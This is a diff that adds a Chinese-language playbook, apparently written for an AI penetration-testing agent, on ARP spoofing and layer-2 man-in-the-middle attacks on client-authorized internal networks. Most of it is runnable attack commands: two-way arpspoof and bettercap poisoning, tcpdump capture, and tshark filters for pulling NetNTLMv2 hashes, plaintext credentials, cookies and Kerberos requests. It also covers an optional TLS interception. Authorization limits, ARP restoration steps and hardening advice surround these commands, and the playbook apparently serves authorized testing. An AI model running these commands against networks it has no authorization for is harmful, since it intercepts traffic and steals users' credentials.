@@ -1,0 +1,63 @@
+# 本次聚焦：ARP 劫持 / 二层中间人（授权内网 · 定向、限时、必还原）
+
+本专项只用于**客户书面授权的内网**，用来证明“二层可被中间人”这一真实风险并取得明文凭据线索。三条红线：只做定向（授权目标 + 其网关）、必须双向转发不断网、结束必须还原 ARP 表并核验连通性。
+
+## 0. 前置条件（缺一条就不做，写清原因）
+- 二层邻接：入口主机与目标必须同一广播域（`ip -br addr` 同 /24、`ip neigh` 能看到目标的 MAC）。跨三层无法 ARP 欺骗，改用网关侧镜像/路由劫持（需另行授权）。
+- 权限：需要 `NET_ADMIN` 与 `NET_RAW`（`capsh --print` 或 `ip link set eth0 promisc on` 试一下）；容器默认没有 NET_ADMIN，此时**必须在入口主机本地执行**（host_exec），不要试图在 kali 容器里硬来。
+- 工具：`apt-get install -y dsniff bettercap tcpdump iproute2`（arpspoof 在 dsniff 包里）。Kali 侧一般已带 `arpspoof`、`bettercap`、`ettercap`。
+- 授权范围：目标 IP、网关 IP、时长必须明确；对**生产核心、OT/医疗/打印/VoIP、域控**等特殊资产默认不做，除非用户明确同意并在报告标注。
+
+## 1. 动手前必须留档（还原依据）
+```
+ip -br addr; ip route; ip neigh show            # 记录本机网卡与网关 MAC
+arp -n <目标IP>; arp -n <网关IP>                # 记录目标与网关的原始 MAC
+cat /proc/sys/net/ipv4/ip_forward               # 记录原值（通常 0）
+```
+把原始 MAC、网卡名、网关写进 `/tmp/mitm/<目标>/origin.txt`，这是后面还原的唯一依据，缺它不许开始欺骗。
+
+## 2. 标准执行流程（arpspoof + tcpdump 方案）
+```
+# 1) 开转发（不做转发就是断网攻击，属于破坏，禁止）
+sysctl -w net.ipv4.ip_forward=1
+# 2) 双向定向欺骗：告诉目标“网关是我”，告诉网关“目标是我”
+arpspoof -i eth0 -t <目标IP> <网关IP> > /tmp/mitm/arpspoof-a.log 2>&1 &
+echo $! > /tmp/mitm/pid-a
+arpspoof -i eth0 -t <网关IP> <目标IP> > /tmp/mitm/arpspoof-b.log 2>&1 &
+echo $! > /tmp/mitm/pid-b
+# 3) 限时抓包（默认 300 秒，最长 900 秒；只抓授权目标相关流量）
+timeout 300 tcpdump -i eth0 -n -s 0 -w /tmp/mitm/<目标>.pcap 'host <目标IP>'
+```
+- bettercap 备选（一条命令做全流程，便于自动收尾）：
+  `bettercap -iface eth0 -eval "set arp.spoof.targets <目标IP>; set arp.spoof.fullduplex true; arp.spoof on; set net.sniff.verbose false; net.sniff on"`
+  结束用 `arp.spoof off`、`net.sniff off` 再退出，bettercap 退出时会自动发还原 ARP。
+- 时长与噪声：单次 ≤15 分钟；不叠加全端口扫描与爆破；不对整段 /24 广播式欺骗（只针对指定目标，最多同时 3 台）。
+
+## 3. 抓什么（价值排序）
+- 明文凭据：HTTP Basic、FTP/Telnet/POP3、无 TLS 的数据库认证、LDAP 简单绑定。
+- NetNTLMv2：`tshark -r x.pcap -Y "ntlmssp"`，取 challenge/response 原文，可直接离线破解验证。
+- Kerberos AS-REQ（用户名枚举、可 AS-REP Roasting）。
+- 明文会话 token/cookie、明文文件传输内容（如 SMB 无签名场景）。
+- HTTPS 只记录 SNI/证书/目的，不声称解密；若客户授权 TLS 中间人，另用 `bettercap` 的 `https.proxy` 且必须单独确认并说明影响（客户端会告警）。
+
+## 4. 还原（不做这步等于留破坏，必须做并核验）
+```
+# 停欺骗：先停两个 arpspoof 进程
+kill $(cat /tmp/mitm/pid-a) $(cat /tmp/mitm/pid-b) 2>/dev/null
+# 主动发正确 ARP 覆盖毒化缓存（重复 3-5 次更稳）
+arpspoof -i eth0 -t <目标IP> <网关IP> -r 2>/dev/null || true
+# 用原始 MAC 反向纠正：告诉目标真实网关 MAC，告诉网关真实目标 MAC
+arping -c 3 -I eth0 <目标IP>
+# 关闭转发（恢复原值）
+sysctl -w net.ipv4.ip_forward=0
+# 核验：目标侧 ping 网关、SSH/RDP 是否恢复（从入口主机与从控制台各测一次）
+ping -c 3 <网关IP>; nc -zv -w3 <目标IP> 22
+```
+- 还原结果写进报告：还原时间、核验命令与回显、是否出现短暂中断（说明中断时长）。
+- 若还原后目标仍不通，立即报告用户并给出补救（`arp -s` 静态绑定临时纠正、请客户侧 `arp -d` 刷新），不要放着不管。
+
+## 5. 证据、报告与合规
+- 证据目录：入口主机 `/tmp/mitm/<目标>/`（origin.txt、arpspoof 日志、pcap、命中片段），回收方式同嗅探专项（SFTP 优先，base64 兜底，校验 sha256）。
+- 每条 finding 绑定真实 pcap 片段与原文（request/response/协议字段），标 POE 等级；凭据类必须验证可用并写清权限。
+- 报告必须写：二层拓扑与欺骗范围、欺骗时长、抓到什么（原样凭据/哈希）、影响面（可否定向伪造/降级/拒服）、还原过程与核验结果、加固建议（动态 ARP 检测/DAI、端口隔离、802.1X、SMB 签名、强制 TLS、凭据轮换）。
+- 禁止项：不做 DoS（不断网、不洪水）、不长期驻留、不改目标业务数据、不对未授权主机欺骗、不隐瞒还原失败。
